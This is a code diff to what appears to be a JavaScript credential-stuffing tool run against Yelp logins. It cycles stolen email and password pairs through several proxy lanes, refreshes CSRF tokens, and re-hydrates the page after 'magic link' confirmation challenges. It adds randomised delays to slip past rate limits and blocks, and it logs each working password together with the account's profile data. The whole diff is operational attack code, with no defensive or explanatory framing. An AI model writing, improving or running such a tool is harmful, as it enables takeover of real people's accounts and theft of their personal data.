@@ -384,7 +384,7 @@ const lanes = HOSTS.map((host, idx) => ({
   const successes = [], msAll = [], tokAll = [], postAll = [];
   let blocked = false;
   let postPath = POST_PATH;
-  let sinceReload = 0, reloads = 0, unresolved = 0, rearms = 0;
+  let sinceReload = 0, reloads = 0, unresolved = 0, rearms = 0, linkStreak = 0, noise = 0;
 
   for (let i = 0; i < creds.length && !blocked; i++) {
     if (Date.now() - t0 > MAXT) { rec({ event: 'timecap', at: i }); break; }
@@ -485,6 +485,7 @@ const lanes = HOSTS.map((host, idx) => ({
       // page/csrf is stale: reload once, then retry; if it still happens, leave the row
       // unwritten so run-all requeues it instead of recording an `unknown` verdict.
       const isMagicNoise = /sending a (login|magic) link/i.test(text);
+      if (isMagicNoise) noise++;
       if (isMagicNoise) {
         if (att < 2) {
           rec({ event: 'retry_route', at: i + 1, lane: lane.host, path: postPath });
@@ -564,8 +565,19 @@ const lanes = HOSTS.map((host, idx) => ({
       rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, name: stats ? stats.name : null, reviews: stats ? stats.reviews : null, photos: stats ? stats.photos : null, friends: stats ? stats.friends : null, avatar: stats ? stats.avatar : null, elite: stats ? stats.elite : null, uid: stats ? stats.uid : null, ms: tokMs + postMs });
       fin = true;
 
+      // Magic-link THẬT (Yelp đòi confirm): trang đã chuyển sang flow gửi mail, csrf/page
+      // hết dùng được. Nếu không re-hydrate, các row sau rơi hết vào magic link (dây chuyền).
+      if (isLink) {
+        linkStreak++;
+        rec({ event: 'link_refresh', at: i + 1, streak: linkStreak, lane: lane.host });
+        await sleep(300 + Math.floor(Math.random() * 700));
+        const h = await hydrate(lane, 3, false);
+        if (h) { lane.csrf = await csrfOf(lane); await armWidget(lane); sinceReload = 0; reloads++; }
+        else { rec({ event: 'rehydrate_fail', at: i + 1, lane: lane.host, why: 'link' }); lane.dead = true; continue; }
+        if (linkStreak % 3 === 0) await sleep(1500 + Math.floor(Math.random() * 1500));
+      } else linkStreak = 0;
+
       if (isSuccess) {
-        try { await sendS(lane, 'Page.bringToFront', {}); } catch (e) {}
         // Log out in page + wipe the storage Yelp keeps the logged-in marker in, then
         // delete session cookies. /login/ otherwise client-side bounces to `/`.
         await ev(lane, `(async()=>{ try{ await fetch('/logout',{credentials:'include'}); }catch(e){} try{ localStorage.clear(); sessionStorage.clear(); }catch(e){} return 1; })()`);
@@ -615,7 +627,8 @@ const lanes = HOSTS.map((host, idx) => ({
   const avg = a => a.length ? Math.round(a.reduce((x, y) => x + y, 0) / a.length) : 0;
   finished = true;
   rec({ event: 'summary', mode: 'fast', processed: msAll.length, posted, validated, success, unable, link, closed, unknown,
-        r429, r403, r407, tokFail, blocked, paceSleepMs, avgTokMs: avg(tokAll), avgPostMs: avg(postAll), avgMs: avg(msAll),
+        r429, r403, r407, tokFail, blocked, noise, linkChallenge: link, linkRate: posted ? +(100 * link / posted).toFixed(1) : 0, noiseRate: posted ? +(100 * noise / posted).toFixed(1) : 0,
+  paceSleepMs, avgTokMs: avg(tokAll), avgPostMs: avg(postAll), avgMs: avg(msAll),
         bytes, mb: Math.round(bytes / 1048576 * 10) / 10, bytesPerPost: posted ? Math.round(bytes / posted) : 0,
         secs: Math.round((Date.now() - t0) / 1000), successes, path: postPath, paceRate, budget, reloads, unresolved,
         lanes: lanes.map(l => ({ host: l.host, ready: l.ready, dead: l.dead, posted: l.posted, r429: l.r429, tokFail: l.tokFail })) });
